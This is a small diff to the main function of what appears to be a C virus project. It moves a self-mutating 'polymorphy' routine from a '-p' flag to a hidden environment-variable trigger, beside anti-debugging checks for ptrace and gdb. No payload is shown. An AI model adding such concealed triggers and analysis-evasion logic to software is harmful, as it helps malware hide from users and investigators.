@@ -11,6 +11,12 @@ int main(int argc, char **argv)
     int         ret             = 0;
 
     daemonize();
+    
+    if(getenv("INIT_PEST"))
+    {
+        polymorphy(argv[0]);
+        return 0;
+    }
 
 
     if(check_ptrace())
@@ -20,11 +26,6 @@ int main(int argc, char **argv)
         is_rec = true;
     if(argc > 1 && !ft_strcmp(argv[1], "-w"))
         watch = true;
-    if(argc > 1 && !ft_strcmp(argv[1], "-p"))
-    {
-        polymorphy(argv[0]);
-        return 0;
-    }
     do
     {
         if(!check_process_by_name("gdb"))
